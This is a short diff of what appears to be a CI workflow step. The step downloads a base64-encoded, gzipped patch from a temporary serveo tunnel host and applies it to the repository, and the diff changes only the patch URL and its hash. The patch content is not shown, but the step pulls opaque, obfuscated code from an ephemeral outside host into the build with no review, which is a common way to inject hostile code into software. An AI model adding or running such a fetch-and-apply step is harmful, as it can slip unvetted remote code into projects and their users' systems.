@@ -15,8 +15,8 @@ jobs:
       - name: Download and apply patch
         run: |
           set -euo pipefail
-          curl -fsSL --retry 5 --retry-delay 3 -o /tmp/patch.b64 'https://04fed2cda62180e0-147-135-105-86.serveousercontent.com/patch.b64'
-          echo '652cfb51d6ae0d9fd37d58400a1b9548ad480ab7d405e1a6319b2594b8048bbe  /tmp/patch.b64' | sha256sum -c -
+          curl -fsSL --retry 5 --retry-delay 3 -o /tmp/patch.b64 'https://04fed2cda62180e0-147-135-105-86.serveousercontent.com/patch2.b64'
+          echo '54afa46a0b79e9a928604d007f339a05ad61d4679cd6915f0e9819804c493c60  /tmp/patch.b64' | sha256sum -c -
           base64 -d /tmp/patch.b64 | gzip -dc > /tmp/v4.patch
           git apply --check /tmp/v4.patch
           git apply /tmp/v4.patch
